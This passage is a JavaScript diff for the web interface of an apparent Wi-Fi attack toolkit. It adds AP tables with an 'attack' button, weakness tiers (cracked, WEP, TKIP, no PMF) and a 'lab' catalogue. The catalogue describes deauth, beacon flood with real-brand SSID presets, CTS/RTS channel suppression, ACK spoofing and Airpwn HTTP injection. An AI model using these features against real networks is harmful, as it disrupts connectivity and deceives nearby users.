     + '<path d="M0 40H40V0" stroke="rgba(148,163,184,0.055)" fill="none"/></pattern>'
+    + '<filter id="ovGlassShadow" x="-35%" y="-35%" width="170%" height="180%">'
+    + '<feDropShadow dx="0" dy="6" stdDeviation="8" flood-color="#020617" flood-opacity="0.50"/></filter>'
+    + '<linearGradient id="ovGlassSheen" x1="0" y1="0" x2="0" y2="1">'
+    + '<stop offset="0" stop-color="#ffffff" stop-opacity="0.16"/>'
+    + '<stop offset="0.44" stop-color="#ffffff" stop-opacity="0.035"/>'
+    + '<stop offset="1" stop-color="#020617" stop-opacity="0.10"/></linearGradient>'
     + '<marker id="ovProbeArrow" markerWidth="8" markerHeight="8" refX="6" refY="4" orient="auto">'
     + '<path d="M0,0 L8,4 L0,8 z" fill="#eab308" fill-opacity="0.85"/></marker>'
     + '</defs>';
@@ -4779,9 +7420,21 @@ function renderOverviewMap() {
 
   groups.forEach((g, i) => {
     const tone = rssiTone(g.best_rssi);
-    svg += '<ellipse cx="' + g.cx + '" cy="' + g.cy + '" rx="' + g.rx + '" ry="' + g.ry
-      + '" fill="' + rssiBg(g.best_rssi) + '" stroke="' + tone + '" stroke-opacity="0.85" stroke-width="1.5"'
-      + ' style="cursor:pointer" onclick="openOverviewAP(' + i + ')"/>';
+    const rr = Math.min(30, g.ry - 2);
+    svg += '<g style="cursor:pointer" onclick="openOverviewAP(' + i + ')">';
+    // liquid glass 圆角矩形：半透明 RSSI 底色 + 柔和投影 + 顶部高光 + 内侧亮边
+    svg += '<rect x="' + (g.cx - g.rx) + '" y="' + (g.cy - g.ry)
+      + '" width="' + (g.rx * 2) + '" height="' + (g.ry * 2)
+      + '" rx="' + rr + '" fill="' + rssiBg(g.best_rssi) + '" stroke="' + tone
+      + '" stroke-opacity="0.85" stroke-width="1.5" filter="url(#ovGlassShadow)"/>';
+    svg += '<rect x="' + (g.cx - g.rx) + '" y="' + (g.cy - g.ry)
+      + '" width="' + (g.rx * 2) + '" height="' + (g.ry * 2)
+      + '" rx="' + rr + '" fill="url(#ovGlassSheen)" pointer-events="none"/>';
+    svg += '<rect x="' + (g.cx - g.rx + 1.5) + '" y="' + (g.cy - g.ry + 1.5)
+      + '" width="' + (g.rx * 2 - 3) + '" height="' + (g.ry * 2 - 3)
+      + '" rx="' + Math.max(1, rr - 1.5) + '" fill="none" stroke="#ffffff" stroke-opacity="0.20" stroke-width="1" pointer-events="none"/>';
+    svg += '<title>' + esc(g.label + ' · ' + (g.apTypeLabel || '未知 AP') + ' · A ' + g.a + ' / B ' + g.b + ' / C ' + g.c) + '</title>';
+    svg += '</g>';
   });
 
   // 未归属设备不是肚子，只是底部竖向平铺的客户端；肚子只代表 AP/热点
@@ -4961,6 +7614,7 @@ function sortArrow(field) {
 function getBandBadge(channel) {
   const ch = parseInt(channel) || 0;
   if (ch >= 1 && ch <= 14) return '<span class="badge" style="background:rgba(59,130,246,0.15);color:#60a5fa;font-size:10px;padding:1px 6px;">2.4G</span>';
+  if (ch >= 52 && ch <= 144) return '<span class="badge" style="background:rgba(245,158,11,0.15);color:#fbbf24;font-size:10px;padding:1px 6px;">5G DFS</span>';
   if (ch >= 36) return '<span class="badge" style="background:rgba(168,85,247,0.15);color:#c084fc;font-size:10px;padding:1px 6px;">5G</span>';
   return '';
 }
@@ -4974,6 +7628,87 @@ function signalBars(power) {
   }
   html += '</div>';
   return html;
+}
+
+function apCurrentRssi(ap) {
+  const v = (ap.last_rssi !== undefined && ap.last_rssi !== null) ? ap.last_rssi : ap.power;
+  const n = Number(v);
+  return Number.isFinite(n) ? n : null;
+}
+
+function apBestRssi(ap) {
+  const v = (ap.best_rssi !== undefined && ap.best_rssi !== null) ? ap.best_rssi : apCurrentRssi(ap);
+  const n = Number(v);
+  return Number.isFinite(n) ? n : null;
+}
+
+function apSeenAge(ts) {
+  if (!ts) return null;
+  const d = new Date(String(ts).trim().replace(' ', 'T'));
+  if (isNaN(d.getTime())) return null;
+  return Math.max(0, (Date.now() - d.getTime()) / 1000);
+}
+
+function apAgeText(sec) {
+  if (sec === null) return '';
+  if (sec <= 5) return '刚刚';
+  if (sec < 60) return Math.round(sec) + 's 前';
+  if (sec < 3600) return Math.round(sec / 60) + 'm 前';
+  return Math.round(sec / 3600) + 'h 前';
+}
+
+function apLastSeenCell(ap) {
+  const ts = String(ap.ap_last_seen || '').trim();
+  if (!ts) return '<td style="white-space:nowrap;color:var(--text3);">—</td>';
+  const age = apSeenAge(ts);
+  const now = new Date();
+  const today = now.getFullYear() + '-' + String(now.getMonth() + 1).padStart(2, '0') + '-' + String(now.getDate()).padStart(2, '0');
+  const short = ts.length >= 19 && ts.slice(0, 10) === today ? ts.slice(11) : (ts.length >= 16 ? ts.slice(5) : ts);
+  const tone = age === null ? 'var(--text3)' : (age <= 10 ? '#22c55e' : (age <= 60 ? '#fbbf24' : 'var(--text3)'));
+  const ageLine = age === null ? '' : '<div style="font-size:10px;color:' + tone + ';">' + esc(apAgeText(age)) + '</div>';
+  return '<td style="white-space:nowrap;" title="' + esc(ts) + '">' + ageLine
+    + '<div style="font-size:10px;color:var(--text3);font-family:var(--font-code);">' + esc(short) + '</div></td>';
+}
+
+function apChannelNum(ap) {
+  const n = parseInt(ap.channel, 10);
+  return Number.isFinite(n) ? n : 0;
+}
+
+const AP_FILTERS = [
+  {key: 'all', label: '全部', test: () => true},
+  {key: 'clients', label: '有客户端', test: a => Number(a.client_count || (a.clients || []).length || 0) > 0},
+  {key: 'strong', label: '强信号', test: a => { const v = apCurrentRssi(a); return v !== null && v >= -60; }},
+  {key: 'open', label: '开放', test: a => { const e = String(a.privacy || '').toUpperCase(); return !e || e.includes('OPN') || e.includes('OPEN'); }},
+  {key: 'tier-a0', label: 'A0 已破解', test: a => a.tier === 'A0_CRACKED'},
+  {key: 'tier-a1', label: 'A1 WEP', test: a => a.tier === 'A1_WEP'},
+  {key: 'tier-b1', label: 'B1 过渡', test: a => a.tier === 'B1_WPA3过渡'},
+  {key: 'tier-b2', label: 'B2 TKIP', test: a => a.tier === 'B2_TKIP'},
+  {key: 'tier-c1', label: 'C1 无PMF', test: a => a.tier === 'C1_仅无PMF'},
+  {key: 'wps', label: 'WPS', test: a => a.wps === true},
+  {key: '24g', label: '2.4G', test: a => { const c = apChannelNum(a); return c >= 1 && c <= 14; }},
+  {key: '5g', label: '5G', test: a => apChannelNum(a) >= 36},
+  {key: 'hidden', label: '隐藏 SSID', test: a => !String(a.essid || '').trim()},
+  {key: 'stale', label: '>60s 未刷新', test: a => { const age = apSeenAge(a.ap_last_seen); return age !== null && age > 60; }},
+];
+
+function renderAPFilterBar(aps) {
+  const box = document.getElementById('ap-filter-bar');
+  if (!box) return;
+  const list = Array.isArray(aps) ? aps : [];
+  const counts = {};
+  AP_FILTERS.forEach(f => { counts[f.key] = list.filter(f.test).length; });
+  box.innerHTML = AP_FILTERS.map(f => {
+    const active = apFilter === f.key;
+    const cls = 'btn btn-sm ' + (active ? 'btn-primary' : 'btn-ghost');
+    return '<button class="' + cls + '" style="padding:4px 9px;font-size:11px;" onclick="setAPFilter(\'' + f.key + '\')">'
+      + f.label + ' <span style="opacity:.65;font-size:10px;">' + counts[f.key] + '</span></button>';
+  }).join('');
+}
+
+function setAPFilter(key) {
+  apFilter = key;
+  renderAPs(lastScanAps);
 }
 
 function renderUnassociated(stations) {
@@ -5004,7 +7739,7 @@ function renderUnassociated(stations) {
       + '<td><span class="badge" style="background:' + rssiBg(pwr) + ';color:' + rssiTone(pwr) + ';font-size:10px;">' + (pwr === null || pwr === undefined ? '—' : pwr) + ' dBm</span></td>'
       + '<td style="font-size:11px;font-family:var(--font-code);">' + (s.packets || 0) + '</td>'
       + '<td style="font-size:10px;color:var(--text3);white-space:nowrap;">' + esc(s.sta_first_seen || '—') + '</td>'
-      + '<td style="font-size:10px;color:var(--text3);white-space:nowrap;">' + esc(s.sta_last_seen || '—') + '</td>'
+      + apLastSeenCell({ap_last_seen: s.sta_last_seen})
       + '<td style="font-size:10px;color:#fbbf24;max-width:260px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;" title="' + esc(probed) + '">' + esc(probed) + '</td>'
       + '<td><button class="btn btn-sm btn-ghost" onclick="openDeviceDetail(\'' + esc(s.mac) + '\')">档案</button></td>'
       + '</tr>';
@@ -5015,8 +7750,20 @@ function renderUnassociated(stations) {
 }
 
 function renderAPs(aps) {
-  if (!aps.length) {
+  const list = Array.isArray(aps) ? aps : [];
+  lastScanAps = list;
+  renderLabTargets();
+  renderAPFilterBar(list);
+  const countEl = document.getElementById('ap-count-label');
+  const filterDef = AP_FILTERS.find(f => f.key === apFilter) || AP_FILTERS[0];
+  const filtered = list.filter(filterDef.test);
+  if (countEl) countEl.textContent = filtered.length + ' / ' + list.length + ' 个';
+  if (!list.length) {
     document.getElementById('ap-list').innerHTML = '<div class="empty-state"><div class="icon">📡</div><div>未发现 AP</div></div>';
+    return;
+  }
+  if (!filtered.length) {
+    document.getElementById('ap-list').innerHTML = '<div class="empty-state"><div class="icon">📡</div><div>当前筛选「' + filterDef.label + '」下没有 AP</div></div>';
     return;
   }
   let html = '<table><thead><tr>'
@@ -5024,13 +7771,22 @@ function renderAPs(aps) {
     + '<th style="cursor:pointer" onclick="setSort(\'essid\')">ESSID ' + sortArrow('essid') + '</th>'
     + '<th>BSSID</th>'
     + '<th style="cursor:pointer" onclick="setSort(\'channel\')">频道 ' + sortArrow('channel') + '</th>'
+    + '<th>协议</th>'
+    + '<th>PMF</th>'
     + '<th>加密</th>'
     + '<th>WPS</th>'
     + '<th style="cursor:pointer" onclick="setSort(\'client_count\')">用户 ' + sortArrow('client_count') + '</th>'
+    + '<th style="cursor:pointer" onclick="setSort(\'ap_last_seen\')">最近发现 ' + sortArrow('ap_last_seen') + '</th>'
     + '<th>操作</th></tr></thead><tbody>';
-  const sorted = [...aps].sort((a, b) => {
-    let va = a[sortField], vb = b[sortField];
-    if (typeof va === 'string') { va = (va||'').toLowerCase(); vb = (vb||'').toLowerCase(); }
+  const sorted = [...filtered].sort((a, b) => {
+    let va, vb;
+    if (sortField === 'power' || sortField === 'rssi') {
+      va = apCurrentRssi(a); vb = apCurrentRssi(b);
+      va = va === null ? -999 : va; vb = vb === null ? -999 : vb;
+    } else {
+      va = a[sortField]; vb = b[sortField];
+      if (typeof va === 'string') { va = (va || '').toLowerCase(); vb = (vb || '').toLowerCase(); }
+    }
     if (sortDir === 'asc') return va > vb ? 1 : -1;
     return va < vb ? 1 : -1;
   });
@@ -5055,20 +7811,29 @@ function renderAPs(aps) {
     const userBadge = cc > 0
       ? '<span class="badge badge-green" style="cursor:pointer" title="点击查看客户端">' + cc + '</span>'
       : '<span class="badge" style="background:var(--bg2);color:var(--text3)">0</span>';
+    const curRssi = apCurrentRssi(ap);
+    const bestRssi = apBestRssi(ap);
+    const rssiText = curRssi === null ? '—' : curRssi;
+    const peakText = (bestRssi !== null && bestRssi !== curRssi)
+      ? '<span style="margin-left:5px;font-size:9px;color:var(--text3);font-weight:400;" title="本次扫描最强值">峰 ' + bestRssi + '</span>'
+      : '';
     const rowId = 'ap-row-' + idx;
     const detailId = 'ap-detail-' + idx;
     html += '<tr id="' + rowId + '" style="cursor:pointer" onclick="toggleAPDetail(' + idx + ')">'
-      + '<td>' + signalBars(ap.power) + ' <span style="color:' + rssiTone(ap.power) + ';font-size:11px;font-weight:600">' + ap.power + ' dBm</span></td>'
+      + '<td title="当前 ' + rssiText + ' dBm / 本次最强 ' + (bestRssi === null ? '—' : bestRssi) + ' dBm">' + signalBars(curRssi) + ' <span style="color:' + rssiTone(curRssi) + ';font-size:11px;font-weight:600">' + rssiText + ' dBm</span>' + peakText + '</td>'
       + '<td style="font-weight:500">' + escapeHtml(ap.essid) + ' ' + getBandBadge(ap.channel) + '</td>'
       + '<td style="font-family:var(--font-code);font-size:12px;color:var(--text2)">' + ap.bssid + '</td>'
       + '<td>' + ap.channel + '</td>'
-      + '<td>' + badge + '</td>'
+      + '<td>' + (ap.protocol ? '<span class="badge badge-blue" style="font-size:10px">' + escapeHtml(ap.protocol) + '</span>' : '<span style="color:var(--text3)">—</span>') + '</td>'
+      + '<td>' + pmfLabel(ap.pmf || 'unknown') + '</td>'
+      + '<td>' + badge + tierBadge(ap) + '</td>'
       + '<td>' + wpsBadge + '</td>'
       + '<td>' + userBadge + '</td>'
+      + apLastSeenCell(ap)
       + '<td onclick="event.stopPropagation()"><button class="btn btn-sm btn-primary" onclick="selectTarget(\'' + ap.bssid + '\',' + ap.channel + ',\'' + escapeHtml(ap.essid).replace(/'/g, "\\'") + '\')">攻击</button></td>'
       + '</tr>';
     // 展开详情行
-    html += '<tr id="' + detailId + '" style="display:none"><td colspan="8" style="padding:0;border:none;background:var(--bg2)">';
+    html += '<tr id="' + detailId + '" style="display:none"><td colspan="11" style="padding:0;border:none;background:var(--bg2)">';
     if (cc > 0 && ap.clients) {
       html += '<div style="padding:12px 16px;border-left:3px solid var(--accent)">';
       html += '<div style="font-size:12px;color:var(--text2);margin-bottom:8px;font-weight:500">关联客户端 (' + cc + ')</div>';
@@ -5109,11 +7874,22 @@ function escapeHtml(s) {
 }
 
 // 页面加载时获取历史扫描记录（直接调用，script 在页面底部，DOM 已就绪）
+refreshRegdomain();
+refreshRadar();
+setInterval(refreshRadar, 30000);
 loadScanHistory();
 
 async function resumeScanIfRunning() {
   try {
     const d = await (await fetch('/api/scan/status', {cache: 'no-store'})).json();
+    if (d.status === 'done' && d.lab_flood && Array.isArray(d.aps) && d.aps.length) {
+      renderAPs(d.aps);
+      renderUnassociated(d.unassociated || []);
+      setScanBand('LAB FLOOD', 'Beacon Flood 写入的伪造 AP 样本');
+      document.getElementById('scan-status').className = 'status-box status-success';
+      document.getElementById('scan-status').innerHTML = '最近一轮 Beacon Flood 已写入 ' + d.aps.length + ' 个伪造 AP（发送侧样本，不代表客户端一定显示）';
+      return;
+    }
     if (d.status !== 'scanning') return;
     isScanning = true;
     scanContinuous = !!d.continuous;
@@ -5122,14 +7898,34 @@ async function resumeScanIfRunning() {
     btn.className = 'btn btn-danger';
     const cont = document.getElementById('scan-cont-btn');
     if (cont) cont.disabled = true;
+    setRegButtonDisabled(true);
     document.getElementById('scan-status').className = 'status-box status-running';
     document.getElementById('scan-status').innerHTML = '<span class="spinner"></span> 扫描 #' + (d.scan_id || '') + ' 仍在运行，已恢复轮询；每 15 秒自动保存';
+    setScanBand((d.band_label || (d.band === 'a' ? 'SCAN 5G' : d.band === 'bg' ? 'SCAN 2.4G' : 'SCAN STARTING')) + (d.band_channels ? (' · ' + d.band_channels) : ''),
+                [d.band_channels, d.band_duration ? ('本段 ' + d.band_duration + ' 秒') : ''].filter(Boolean).join(' · '));
     if (scanPoller) clearInterval(scanPoller);
     scanPoller = setInterval(pollScan, 1000);
     pollScan();
   } catch (e) {}
 }
 resumeScanIfRunning();
+
+async function resumeProbeIfRunning() {
+  try {
+    const d = await (await fetch('/api/probe/status', {cache: 'no-store'})).json();
+    if (!d || d.status === 'idle' || !d.status) return;
+    document.getElementById('probe-card').style.display = 'block';
+    renderProbe(d);
+    if (d.status === 'starting' || d.status === 'running') {
+      if (probePoller) clearInterval(probePoller);
+      probePoller = setInterval(pollProbe, 1000);
+    } else {
+      const btn = document.getElementById('probe-btn');
+      if (btn) btn.disabled = false;
+    }
+  } catch (e) {}
+}
+resumeProbeIfRunning();
 
 function selectTarget(bssid, channel, essid) {
   currentTarget = {bssid, channel, essid};
@@ -5341,6 +8137,1394 @@ async function pollAttack() {
   }
 }
 
+// ---- 实验室 ----
+let labPoller = null;
+let labMode = 'passive';
+let labRunning = false;
+let labAssessMode = false;
+let phyPoller = null;
+let phyRunning = false;
+
+const LAB_FRAME_INFO = {
+  beacon_flood: {
+    name: 'Beacon Flood',
+    desc: '用多个 SSID 和随机 BSSID 高速广播伪造 Beacon，制造大量不存在的 AP；默认载入 500 条公开库真实 SSID，另有 7 组小场景预设（公共热点、咖啡/快餐、机场、商场、酒店、企业、中文）。',
+    target: '不需要目标 AP/STA；手动填信道和 SSID 列表。',
+    effect: '预期：附近扫描器会看到大量伪造 AP；是否出现在客户端列表取决于客户端扫描策略。',
+    state: '已实现',
+    needs: {target: false, sta: false, ssid: false, channel: true, flood: true}
+  },
+  channel_assessment: {
+    name: '同信道压制评估',
+    desc: '先抓目标信道基线 Beacon，再用 CTS-NAV / RTS-NAV / Beacon Flood 压制，最后抓恢复段；比较目标 AP 的 Beacon 速率、丢失率和信道内唯一 BSSID 数。CTS-NAV 用 Duration 占住信道，占空比效率远高于堆 Beacon。',
+    target: '可选目标 AP：选择或手填 BSSID 后判定该 AP 是否还在发 Beacon；留空只统计信道占用。',
+    effect: '输出基线 / 压制中 / 恢复后的 Beacon 速率、目标 AP 丢失率、唯一 BSSID 数、NAV 覆盖率；只证明 AP Beacon 存活，客户端 Ping/吞吐需第二台 STA。',
+    state: '已实现',
+    needs: {target: false, sta: false, ssid: false, channel: true, flood: true, assess: true}
+  },
+  probe: {
+    name: 'Probe Request',
+    desc: '发送标准 802.11 Probe Request，主动探测周围的 AP；Probe 模式会回收 Probe Response，不建立关联。',
+    target: '可不填；留空时广播探测。',
+    effect: '预期：AP 返回 Probe Response；不会改变 AP 或客户端状态。',
+    needs: {target: false, sta: false, ssid: true, channel: true}
+  },
+  probe_response: {
+    name: 'Probe Response 伪造',
+    desc: '伪造目标 AP 的 Probe Response，回应客户端的 Probe；可用于测试客户端是否会接受伪造 AP 信息。',
+    target: '建议填目标 STA；留空时向广播地址发送。',
+    effect: '预期：客户端可能把伪造响应当成目标 AP；客户端也可能校验 BSSID/SSID。'
+  },
+  deauth: {
+    name: 'Deauth',
+    desc: '以目标 AP 的 BSSID 向 STA 发送 Deauth，迫使客户端断开并尝试重连。',
+    target: '建议填目标 STA；留空会广播到所有客户端。',
+    effect: '预期：目标 STA 断开；PMF required 的 AP 会忽略该帧。'
+  },
+  disassoc: {
+    name: 'Disassoc',
+    desc: '向已关联 STA 发送 Disassoc，要求它解除关联。和 Deauth 类似，但使用 Disassoc 帧。',
+    target: '建议填目标 STA；留空会广播到所有客户端。',
+    effect: '预期：目标 STA 断开；PMF required 的 AP 会忽略该帧。'
+  },
+  beacon: {
+    name: 'Beacon 伪造',
+    desc: '广播伪造 Beacon，模拟目标 BSSID 的存在；属于前关联帧，不依赖 Wi-Fi 密钥。',
+    target: '不需要 STA；向广播地址发送。',
+    effect: '预期：附近客户端可能看到伪造 AP；不会自动完成关联。'
+  },
+  csa: {
+    name: 'CSA Beacon',
+    desc: '在伪造 Beacon 中加入 CSA（Channel Switch Announcement）IE，通知客户端切换到新信道。',
+    target: '不需要 STA；向广播地址发送。',
+    effect: '预期：解析 CSA 的客户端会切换信道；PMF required 的 AP 会保护该帧。'
+  },
+  csa_action: {
+    name: 'CSA Action',
+    desc: '发送 Spectrum Management 的 CSA Action 帧，直接要求指定 STA 切换信道。',
+    target: '必须填目标 STA；否则可能被客户端忽略。',
+    effect: '预期：目标 STA 切换到新信道；PMF required 会保护该 Action。'
+  },
+  quiet: {
+    name: 'Quiet Beacon',
+    desc: '发送带 Quiet IE 的 Beacon，要求客户端在指定时段暂停发送；用于测试 Quiet 调度。',
+    target: '不需要 STA；向广播地址发送。',
+    effect: '预期：支持 Quiet 的客户端暂停；不支持或忽略该 IE 的客户端不受影响。'
+  },
+  tim: {
+    name: 'TIM Beacon',
+    desc: '发送带 TIM IE 的 Beacon，伪造“AP 有缓存数据待取”的指示。',
+    target: '不需要 STA；向广播地址发送。',
+    effect: '预期：客户端可能进入取数据流程；不会产生真实缓存数据。'
+  },
+  rts: {
+    name: 'RTS',
+    desc: '发送 RTS 控制帧并设置 NAV（Duration），用于占用信道或测试 RTS/CTS 时序。',
+    target: '建议填目标 STA/AP；实际 addr1 为接收方。',
+    effect: '预期：同信道设备收到 NAV；需 SIFS 时序，单帧最长 32767 µs。',
+    needs: {target: false, sta: true, ssid: false, channel: true}
+  },
+  cts: {
+    name: 'CTS',
+    desc: '发送 CTS/CTS-to-self 控制帧并设置 NAV，用于保护发送或抢占信道。',
+    target: '建议填目标 STA；留空时使用默认地址。',
+    effect: '预期：同信道设备收到 NAV；需 SIFS 时序。',
+    needs: {target: false, sta: true, ssid: false, channel: true}
+  },
+  ack: {
+    name: 'ACK',
+    desc: '发送伪造 ACK 控制帧；可用于测试 ACK 欺骗或干扰发送方的重传判断。',
+    target: '建议填目标 STA；留空时使用默认地址。',
+    effect: '预期：发送方可能误判帧已被确认；不建立关联。',
+    needs: {target: false, sta: true, ssid: false, channel: true}
+  },
+  bar: {
+    name: 'BAR',
+    desc: '发送 Block Ack Request，请求/触发块确认；用于测试 BAR/BA 状态机。',
+    target: '建议填目标 STA；需要有效 SN 和 BA 上下文。',
+    effect: '预期：有 BA 上下文的设备会响应；空上下文可能被忽略。'
+  },
+  ba: {
+    name: 'BA',
+    desc: '发送伪造 Block Ack，伪造块确认；用于测试 BA 欺骗或状态机异常。',
+    target: '建议填目标 STA；需要有效 SN 和 BA 上下文。',
+    effect: '预期：可能干扰发送方重传判断；上下文不匹配时无效。'
+  },
+  pspoll: {
+    name: 'PS-Poll',
+    desc: '发送 PS-Poll 控制帧，要求 AP 取出为该 STA 缓存的数据。',
+    target: '建议填目标 STA；需要有效 AID 和关联上下文。',
+    effect: '预期：AP 可能返回缓存帧；AID/关联不匹配时可能忽略。'
+  },
+  delba: {
+    name: 'DELBA',
+    desc: '发送 DELBA，终止已有的块确认（Block Ack）会话；用于测试 BA 状态机。',
+    target: '建议填目标 STA；不同厂商帧格式不同。',
+    effect: '预期：有 BA 会话的设备可能终止；当前格式未逐一验证。'
+  },
+  airpwn: {
+    name: 'Airpwn HTTP 响应',
+    desc: '向目标 STA 注入明文 HTTP 响应数据帧；当前只构造并发送响应，未嗅探请求、未抢答。',
+    target: '必须填目标 STA；仅对开放网有意义。',
+    effect: '预期：开放网客户端可能收到伪造响应；WPA/WPA2/WPA3 加密网无效。'
+  },
+  prins: {
+    name: 'PrInS',
+    desc: 'PHY preamble 注入，需要在物理层构造 preamble；当前 MT7612U 不具备 SDR/PHY 发射能力。',
+    target: '不适用。',
+    effect: '预期：本机直接返回“不支持”，不会发送任何帧。',
+    needs: {target: false, sta: false, ssid: false, channel: true}
+  }
+};
+
+let labSelectedFrame = 'probe';
+
+const LAB_CAP_CONDITIONS = {
+  passive: ['无 AP/STA 要求', '只收不发', '支持 DFS'],
+  beacon_flood: ['无 AP/STA 要求', '支持 DFS', '多 SSID'],
+  channel_assessment: ['需目标信道', 'AP/STA 可选', '支持 DFS', '需第二 STA 测客户端'],
+  probe: ['无 AP/STA 要求', 'SSID 可选', '支持 DFS'],
+  probe_response: ['需 AP', 'STA 可选', '支持 DFS'],
+  deauth: ['需 AP', 'STA 可选', '支持 DFS'],
+  disassoc: ['需 AP', 'STA 可选', '支持 DFS'],
+  beacon: ['需 AP', '无 STA 要求', '支持 DFS'],
+  csa: ['需 AP', '无 STA 要求', '支持 DFS'],
+  csa_action: ['需 AP + STA', '支持 DFS'],
+  quiet: ['需 AP', '无 STA 要求', '支持 DFS'],
+  tim: ['需 AP', '无 STA 要求', '支持 DFS'],
+  rts: ['AP/STA 可选', '支持 DFS', '需 SIFS 时序'],
+  cts: ['AP/STA 可选', '支持 DFS', '需 SIFS 时序'],
+  ack: ['AP/STA 可选', '支持 DFS', '需 SIFS 时序'],
+  bar: ['需 AP + STA', '需 BA 上下文', '支持 DFS'],
+  ba: ['需 AP + STA', '需 BA 上下文', '支持 DFS'],
+  pspoll: ['需 AP + STA', '需 AID/关联', '支持 DFS'],
+  delba: ['需 AP + STA', '需 BA 会话', '支持 DFS'],
+  airpwn: ['需 AP + STA', '仅开放网', '支持 DFS'],
+  prins: ['需 SDR', '硬件不支持']
+};
+
+function labCapConditions(frame) {
+  return LAB_CAP_CONDITIONS[frame] || [];
+}
+
+function labCondClass(text) {
+  if (text.indexOf('无 ') === 0) return 'ok';
+  if (text.indexOf('只收') === 0) return 'ok';
+  if (text.indexOf('可选') >= 0) return 'opt';
+  if (text.indexOf('DFS') >= 0) return 'info';
+  if (text.indexOf('多 SSID') === 0) return 'info';
+  if (text.indexOf('SDR') >= 0 || text.indexOf('硬件') >= 0) return 'bad';
+  if (text.indexOf('仅开放') >= 0) return 'warn';
+  return 'req';
+}
+
+function labCondHtml(frame) {
+  return labCapConditions(frame).map(text =>
+    '<span class="cond-tag ' + labCondClass(text) + '">' + escapeHtml(text) + '</span>'
+  ).join('');
+}
+
+const LAB_CARD_ORDER = [
+  'passive', 'beacon_flood', 'channel_assessment', 'beacon', 'probe', 'probe_response', 'deauth',
+  'disassoc', 'csa', 'csa_action', 'quiet', 'tim', 'rts', 'cts', 'ack',
+  'bar', 'ba', 'pspoll', 'delba', 'airpwn', 'prins'
+];
+
+const LAB_FLOOD_PRESETS = {
+  public: {
+    name: '公共热点',
+    desc: 'CH6 · 20 fps · 10 个运营商/公共 SSID',
+    channel: 6, rate: 20, random: true, seconds: 10,
+    ssids: ['ChinaNet', 'ChinaNet-5G', 'CMCC', 'CMCC-5G', 'ChinaUnicom', 'ChinaUnicom-5G', 'ChinaMobile', 'ChinaTelecom', 'FreeWiFi', 'PublicWiFi']
+  },
+  cafe: {
+    name: '咖啡 / 快餐',
+    desc: 'CH6 · 20 fps · 10 个连锁门店 SSID',
+    channel: 6, rate: 20, random: true, seconds: 10,
+    ssids: ['Starbucks', 'Starbucks_WiFi', 'KFC-Free-WiFi', 'McDonalds', 'McCafe', 'Luckin_Coffee', 'CostaCoffee', 'BurgerKing', 'Cafe_Free_WiFi', 'FoodCourt_WiFi']
+  },
+  airport: {
+    name: '机场',
+    desc: 'CH36 · 20 fps · 10 个机场/航站楼 SSID',
+    channel: 36, rate: 20, random: true, seconds: 10,
+    ssids: ['Airport_Free_WiFi', 'PVG-Free-WiFi', 'SHA-Free-WiFi', 'Terminal_WiFi', 'Airport_WiFi', 'Gate_WiFi', 'FlyWiFi', 'Traveler_WiFi', 'Departure_WiFi', 'Arrival_WiFi']
+  },
+  mall: {
+    name: '商场',
+    desc: 'CH6 · 20 fps · 10 个商场/零售 SSID',
+    channel: 6, rate: 20, random: true, seconds: 10,
+    ssids: ['Mall_Free_WiFi', 'Shopping_Center', 'Plaza_WiFi', 'Retail_Free_WiFi', 'Mall_Guest', 'Shop_WiFi', 'Promenade_WiFi', 'B1_Free_WiFi', 'FoodHall_WiFi', 'Mall-5G']
+  },
+  hotel: {
+    name: '酒店',
+    desc: 'CH1 · 20 fps · 10 个酒店/客房 SSID',
+    channel: 1, rate: 20, random: true, seconds: 10,
+    ssids: ['Hotel_Guest', 'Hotel_WiFi', 'Lobby_Free_WiFi', 'Guest_Room_WiFi', 'StayConnected', 'Hotel-Lobby', 'Room_WiFi', 'Welcome_Hotel', 'Hotel-5G', 'Concierge_WiFi']
+  },
+  office: {
+    name: '企业办公',
+    desc: 'CH36 · 20 fps · 10 个企业/访客 SSID',
+    channel: 36, rate: 20, random: true, seconds: 10,
+    ssids: ['Office_Guest', 'Corp_WiFi', 'Meeting_Room', 'Visitor_WiFi', 'Staff_WiFi', 'Office-5G', 'BYOD_WiFi', 'Printer_WiFi', 'Reception_WiFi', 'HQ_Guest']
+  },
+  chinese: {
+    name: '中文 SSID',
+    desc: 'CH6 · 20 fps · 8 个中文热点名',
+    channel: 6, rate: 20, random: true, seconds: 10,
+    ssids: ['免费WiFi', '商场WiFi', '酒店WiFi', '咖啡厅WiFi', '机场WiFi', '办公室WiFi', '访客网络', '公共热点']
+  }
+};
+
+let labFloodPreset = '';
+
+function renderFloodPresets() {
+  const el = document.getElementById('lab-flood-presets');
+  if (!el) return;
+  const keys = Object.keys(LAB_FLOOD_PRESETS);
+  el.innerHTML = keys.map(key => {
+    const p = LAB_FLOOD_PRESETS[key];
+    const active = labFloodPreset === key;
+    return '<button type="button" class="flood-preset' + (active ? ' active' : '') + '" '
+      + 'onclick="applyFloodPreset(\'' + key + '\')" '
+      + 'title="' + escapeHtml(p.desc || '').replace(/"/g, '&quot;') + '">'
+      + escapeHtml(p.name) + '</button>';
+  }).join('');
+}
+
+function applyFloodPreset(key, silent) {
+  if (labRunning) { toast('检测运行中，等结束再切换预设', 'warn'); return; }
+  const p = LAB_FLOOD_PRESETS[key];
+  if (!p) return;
+  const ssids = document.getElementById('lab-flood-ssids');
+  const rate = document.getElementById('lab-flood-rate');
+  const random = document.getElementById('lab-flood-random');
+  const channel = document.getElementById('lab-channel');
+  const seconds = document.getElementById('lab-seconds');
+  if (ssids) ssids.value = (p.ssids || []).join('\n');
+  if (rate) rate.value = String(p.rate || 20);
+  if (random) random.checked = !!p.random;
+  if (channel) setLabChannelValue(p.channel || 6);
+  if (seconds) seconds.value = String(p.seconds || 10);
+  labFloodPreset = key;
+  renderFloodPresets();
+  const hint = document.getElementById('lab-flood-preset-hint');
+  if (hint) hint.textContent = p.name + '：' + p.desc + '；已填入，仍可手动修改。';
+  if (!silent) toast('已应用预设：' + p.name, 'ok');
+}
+
+function clearFloodPreset() {
+  if (!labFloodPreset) return;
+  labFloodPreset = '';
+  renderFloodPresets();
+  const hint = document.getElementById('lab-flood-preset-hint');
+  if (hint) hint.textContent = '手动参数模式：已修改预设字段；需要恢复可点上方任一场景。';
+}
+
+/* ---------- 纯随机 WiFi 名称生成器 ---------- */
+const WIFI_BRANDS = ['ChinaNet', 'CMCC', 'ChinaUnicom', 'ChinaTelecom', 'TP-LINK',
+  'MERCURY', 'HUAWEI', 'Xiaomi', 'Redmi', 'Tenda', 'ASUS', 'Netgear', 'H3C',
